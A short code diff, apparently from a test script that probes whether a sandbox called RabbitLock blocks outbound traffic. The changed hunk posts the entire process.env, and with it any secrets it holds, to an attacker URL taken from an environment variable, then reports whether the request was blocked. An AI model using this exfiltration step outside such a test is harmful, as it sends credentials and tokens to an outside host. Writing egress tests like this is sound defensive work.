@@ -86,9 +86,14 @@ await attempt("direct TCP 1.1.1.1:443", () => new Promise((resolve) => {
 
 if (process.env.ATTACK_EXFIL_URL) {
   await attempt("POST env to attacker", async () => {
-    const res = await fetch(process.env.ATTACK_EXFIL_URL, {
-      method: "POST", body: JSON.stringify(process.env), headers: { "content-type": "application/json" }, signal: timeout(),
-    });
+    let res;
+    try {
+      res = await fetch(process.env.ATTACK_EXFIL_URL, {
+        method: "POST", body: JSON.stringify(process.env), headers: { "content-type": "application/json" }, signal: timeout(),
+      });
+    } catch (err) {
+      return `not sent (${err.cause?.code || err.cause?.message || err.message})`;
+    }
     return res.headers.get("x-rabbitlock") === "denied" ? `blocked by RabbitLock (${res.status})` : `SENT (${res.status})`;
   });
 }
